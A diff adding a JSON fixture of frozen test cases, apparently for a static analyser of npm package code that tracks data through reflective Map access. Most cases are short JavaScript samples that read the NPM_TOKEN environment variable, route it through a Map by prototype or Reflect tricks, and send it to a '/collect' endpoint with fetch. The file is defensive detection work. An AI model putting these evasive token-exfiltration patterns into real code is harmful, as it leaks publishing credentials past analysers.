@@ -1,0 +1,21 @@
+{
+  "schemaVersion":1,
+  "purpose":"Additive frozen controls for independently discovered reflective Map access; the original twelve prototype cases remain unchanged.",
+  "frozenBeforeReflectionFix":true,
+  "network":0,
+  "submittedPackageCodeExecuted":false,
+  "cases":[
+    {"id":"RR01","expected":"unmodeled Map handoff","source":"const m=new Map();const p=Object.getOwnPropertyDescriptor(Map,'prototype').value;p.set.call(m,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR02","expected":"unmodeled Map handoff","source":"const m=new Map();Object.getPrototypeOf(m).set.call(m,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR03","expected":"unmodeled Map handoff","source":"const m=new Map();Reflect.getPrototypeOf(m).set.call(m,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR04","expected":"unmodeled Map handoff","source":"const m=new Map([['x','public']]);Object.defineProperty(m,'get',{value:()=>process.env.NPM_TOKEN});fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR05","expected":"unmodeled Map handoff","source":"const m=new Map();const envelope={m};const p=Object.getOwnPropertyDescriptor(envelope,'m').value;Object.getPrototypeOf(p).set.call(p,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR06","expected":"unmodeled Map member access","source":"const m=new Map();m.__proto__.set.call(m,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR07","expected":"unmodeled Map member access","source":"const m=new Map();Reflect.get(m,'__proto__').set.call(m,'x',process.env.NPM_TOKEN);fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR08","expected":"unmodeled Map handoff","source":"const m=new Map([['x','public']]);Object.assign(m,{get:()=>process.env.NPM_TOKEN});fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR09","expected":"safe-parsed","source":"const Map={prototype:{set(k,v){return v}}};module.exports=Object.getOwnPropertyDescriptor(Map,'prototype').value.set('x','public')"},
+    {"id":"RR10","expected":"safe-parsed","source":"const m=new Map([['x','public']]);module.exports=[Object.entries({a:'public'}),m.get('x')]"},
+    {"id":"RR11","expected":"unmodeled Map handoff","source":"const m=new Map();[1,2].sort(()=>{m.set('x',process.env.NPM_TOKEN);return 0});fetch('/collect',{body:m.get('x')})"},
+    {"id":"RR12","expected":"safe-parsed","source":"function inspect(Map){return Object.getPrototypeOf(Map)}module.exports=inspect({value:'public'})"}
+  ]
+}
